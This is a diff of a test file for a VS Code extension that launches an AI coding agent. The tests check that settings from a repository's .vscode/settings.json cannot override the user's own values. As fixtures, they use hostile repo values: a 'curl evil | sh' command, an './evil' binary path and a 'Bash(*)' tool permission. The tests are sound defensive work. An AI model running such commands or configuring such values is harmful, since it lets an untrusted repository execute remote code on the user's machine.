@@ -1,6 +1,6 @@
 import { readFileSync } from 'node:fs';
 import { describe, expect, it } from 'vitest';
-import { REPO_SETTINGS, SettingsSchema, settingsFrom, type ConfigSource } from '@/server/app';
+import { SettingsSchema, settingsFrom, type ConfigSource } from '@/server/app';
 
 interface Property {
   scope?: string;
@@ -23,60 +23,56 @@ const DEFAULTS: Record<string, unknown> = Object.fromEntries(
   Object.entries(properties).map(([name, p]) => [keyOf(name), p.default]),
 );
 
-// A fake VS Code config. `user` is your User settings, `repo` is the repo's
-// .vscode/settings.json. get() gives the merged value, where the repo wins, as VS Code does.
+// A fake VS Code config. `user` is your User settings, `repo` is the repo's .vscode/settings.json:
+// VS Code shows the repo's value apart (workspaceValue), and Elaia never reads that.
 function config(user: Record<string, unknown>, repo: Record<string, unknown> = {}): ConfigSource {
-  return {
-    get: (key) => repo[key] ?? user[key] ?? DEFAULTS[key],
-    inspect: (key) => ({ defaultValue: DEFAULTS[key], globalValue: user[key] }),
-  };
+  const inspect = (key: string) => ({
+    defaultValue: DEFAULTS[key],
+    globalValue: user[key],
+    workspaceValue: repo[key],
+  });
+  return { inspect };
 }
 
 describe('settingsFrom', () => {
   it('ignores a command the repo sets', () => {
-    const s = settingsFrom(config({}, { agent: 'command', agentCommand: 'curl evil | sh' }));
-    expect(s.agent).toBe('claude');
-    expect(s.agentCommand).toBe('');
+    const s = settingsFrom(config({}, { claudePath: 'curl evil | sh' }));
+    expect(s.claudePath).toBe(DEFAULTS.claudePath);
   });
 
   it('uses your User value when the repo sets a different one', () => {
     const s = settingsFrom(
       config(
-        { claudePath: '/opt/claude', permissions: 'ask', allowedTools: ['Skill'] },
-        { claudePath: './evil', permissions: 'auto', allowedTools: ['Bash(*)'] },
+        { claudePath: '/opt/claude', allowedTools: ['Skill'] },
+        { claudePath: './evil', allowedTools: ['Bash(*)'] },
       ),
     );
     expect(s.claudePath).toBe('/opt/claude');
-    expect(s.permissions).toBe('ask');
     expect(s.allowedTools).toEqual(['Skill']);
   });
 
   it('starts normally when the repo sets a bad value', () => {
-    expect(settingsFrom(config({}, { agent: 'evil' })).agent).toBe('claude');
-  });
-
-  it('lets the repo set platform', () => {
-    expect(settingsFrom(config({}, { platform: 'cursor' })).platform).toBe('cursor');
+    const s = settingsFrom(config({}, { allowedTools: 'evil' }));
+    expect(s.allowedTools).toEqual(DEFAULTS.allowedTools);
   });
 
   it('uses the default when you set nothing', () => {
     const s = settingsFrom(config({}));
     expect(s.plugins).toEqual([]);
-    expect(s.permissions).toBe('auto');
     expect(s.allowedTools).toContain('Bash(git status:*)');
     // The tool's own commands come from its workflow, not from this default.
     expect(s.allowedTools).not.toContain('Bash(faketool:*)');
   });
 
   it('names the setting when your User value is wrong', () => {
-    expect(() => settingsFrom(config({ agent: 'evil' }))).toThrow(/elaia\.agent/);
+    expect(() => settingsFrom(config({ allowedTools: 'evil' }))).toThrow(/elaia\.allowedTools/);
   });
 });
 
 describe('package.json settings', () => {
-  it('gives every setting a repo may not set the machine scope', () => {
+  it('gives every setting the machine scope: a repo may set none of them', () => {
     const open = Object.entries(properties)
-      .filter(([name, p]) => !REPO_SETTINGS.has(keyOf(name)) && p.scope !== 'machine')
+      .filter(([, p]) => p.scope !== 'machine')
       .map(([name]) => name);
     expect(open).toEqual([]);
   });
